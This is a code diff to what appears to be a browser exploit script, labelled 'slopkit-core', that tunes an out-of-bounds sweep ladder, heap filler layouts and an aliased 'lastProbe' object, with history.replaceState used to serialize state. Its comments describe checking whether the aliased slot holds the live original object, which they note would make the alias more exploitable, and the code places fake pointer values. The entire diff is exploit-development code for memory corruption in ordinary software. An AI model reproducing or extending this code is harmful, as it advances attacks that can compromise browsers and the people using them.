@@ -241,7 +241,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-16";
+const REVISION = "slopkit-core-17";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -947,12 +947,12 @@ function resetAttemptState() {
 //
 // `tail` is the OOB distance: table = fl - tail, index = fl - 1.
 const SWEEP_LADDER = [
-  { fl: 0x7ff0, ci: 0xffff, last: "tail", tail: 2 },
-  { fl: 0x7ff0, ci: 0xffff, last: "tail", tail: 8 },
-  { fl: 0x7ff0, ci: 0xffff, last: "tail", tail: 32 },
-  { fl: 0x400, ci: 0xffff, last: "tail", tail: 2 },
-  { fl: 0x400, ci: 0xffff, last: "tail", tail: 8 },
-  { fl: 0x400, ci: 0xffff, last: "tail", tail: 32 },
+  { fl: 0x7ff0, ci: 0xffff, last: "tag" },
+  { fl: 0x7ff0, ci: 0xffff, last: "tag" },
+  { fl: 0x400, ci: 0xffff, last: "tag" },
+  { fl: 0x400, ci: 0xffff, last: "tag" },
+  { fl: 0x100, ci: 0x400, last: "tag" },
+  { fl: 0x100, ci: 0x400, last: "tag" },
 ];
 
 let sweepLadder = null;
@@ -960,6 +960,11 @@ let sweepIndex = 0;
 let lastSlotMode = "obj";   // "obj" | "tag" | "dbl" | "dblenc" | "tail"
 let lastTagValue = 0;
 let tailCount = 8;          // numbers at the end of the filler: object-table shrink
+// run57: the alias always resolves to the last object, so the only remaining
+// question about this bug is whether the slot holds a clone of that object or
+// the original itself. A live original would make the alias far more valuable
+// than a copy, because the object can still be manipulated from the outside.
+let lastProbe = null;
 
 function initSweep() {
   let q = null;
@@ -1146,11 +1151,14 @@ function buildAndStoreGraph() {
     fillerGraph[pos++] = huge + BigInt(b);
   while (pos < FILLER_LEN) fillerGraph[pos++] = {};
 
-  // run55: the alias lands on the last slot, so the last slot is the lever.
+  // run55: the alias lands on the last object, so the last object is the lever.
   // "tag" makes it an object we can recognise by its property, "dbl" leaves a
   // placeholder that storeLastDouble() replaces once fakeAddress is known.
   if (lastSlotMode === "tag" && FILLER_LEN > 0) {
-    fillerGraph[FILLER_LEN - 1] = { probe: 0x51 + (lastTagValue & 0xf) };
+    lastProbe = { probe: 0x51 + (lastTagValue & 0xf) };
+    fillerGraph[FILLER_LEN - 1] = lastProbe;
+  } else if (FILLER_LEN > 0) {
+    lastProbe = fillerGraph[FILLER_LEN - 1];
   }
 
   outerGraph = new Array(CONTROL_INDEX + 1);
@@ -1339,6 +1347,8 @@ function describeState(state, candidate) {
   emit(
     "SSV-STATE-FIND",
     `root=${rootHit}-filler=${fillerHit}` +
+      `-same=${candidate === lastProbe}` +
+      `-dup=${candidate === state[1]}` +
       `-r0last=${SHORT(state[0] && state[0][FILLER_LEN - 1])}` +
       `-r1=${SHORT(state[1])}-r2=${SHORT(state[DUPLICATE_INDEX])}`,
   );
@@ -1407,6 +1417,10 @@ function storeLastDouble(pointer) {
     history.replaceState(root, "");
     fillerGraph = filler;
     outerGraph = root;
+    lastProbe =
+      tail > 0 && lastSlotMode === "tail"
+        ? filler[FILLER_LEN - tail - 1]
+        : filler[FILLER_LEN - 1];
     emit(
       "SSV-STORE-LASTDBL",
       `at=${FILLER_LEN - 1}-bits=${hex(pointer)}-mode=${lastSlotMode}` +
